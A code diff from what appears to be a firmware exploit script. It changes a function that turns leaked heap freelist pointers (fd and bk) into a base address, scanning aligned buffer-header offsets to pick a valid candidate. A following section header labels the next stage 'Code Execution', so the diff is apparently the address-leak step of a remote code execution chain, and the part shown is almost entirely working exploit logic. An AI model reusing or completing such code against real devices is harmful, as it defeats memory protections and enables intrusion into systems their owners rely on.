@@ -528,27 +528,45 @@ def derive_N(addr, pref, valid, fw):
 
     vprint(f'  [LEAK] fd = 0x{fd:016x}  bk = 0x{bk:016x}')
 
-    # bk points to whichever receive-slot header was active for this boot:
-    # normally N+buf_hdr, but sometimes the warm/alt slot N+buf_hdr+0x118.
-    # N is n_align-aligned, so try the nominal offset first, then align-down.
     n_lo, n_hi = fw['n_range']
     align = fw['n_align']
-    candidates = [bk - fw['buf_hdr'], bk & ~(align - 1)]
-    N = None
-    for cand in candidates:
-        fd_off = fd - cand
-        if (cand % align == 0 and n_lo <= cand <= n_hi
-                and fw['pool_start'] <= fd_off <= fw['pool_end']):
-            N = cand
-            break
-    if N is None:
-        vprint(f'  [LEAK] REJECT: bk=0x{bk:x} fd=0x{fd:x} (candidates '
-               f'{", ".join(hex(c) for c in candidates)})')
-        return None
+    ps, pe = fw['pool_start'], fw['pool_end']
+    std_hdr = fw['buf_hdr']
 
-    fd_off = fd - N
-    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}')
-    return N
+    # Scan all aligned buf_hdr offsets where fd also lands in the pool.
+    # Prefer buf_hdr >= std_hdr (buffer only moves forward) and closest.
+    remainder = bk % align
+    candidates = []
+    for buf_hdr in range(remainder, pe, align):
+        if buf_hdr < ps:
+            continue
+        N = bk - buf_hdr
+        if not (n_lo <= N <= n_hi):
+            continue
+        fd_off = fd - N
+        if ps <= fd_off <= pe:
+            before = buf_hdr < std_hdr
+            dist = abs(buf_hdr - std_hdr)
+            candidates.append((before, dist, N, fd_off, buf_hdr))
+
+    if candidates:
+        candidates.sort()
+        for i, (bf, d, n, fo, bh) in enumerate(candidates):
+            tag = '*' if i == 0 else ' '
+            vprint(f'  [LEAK] {tag} candidate: N=0x{n:x}  buf_hdr=0x{bh:x}'
+                   f'  fd_off=0x{fo:x}  dist=0x{d:x}'
+                   f'{"  (before std)" if bf else ""}')
+        _, _, N, fd_off, buf_hdr = candidates[0]
+        if len(candidates) > 1:
+            print(f'  [LEAK] {len(candidates)} candidates — '
+                  f'picked buf_hdr=0x{buf_hdr:x} (dist=0x{candidates[0][1]:x})')
+        vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
+               f'  (buf_hdr=0x{buf_hdr:x})')
+        return N
+
+    vprint(f'  [LEAK] REJECT: no candidate produced valid N '
+           f'(bk=0x{bk:x} fd=0x{fd:x})')
+    return None
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
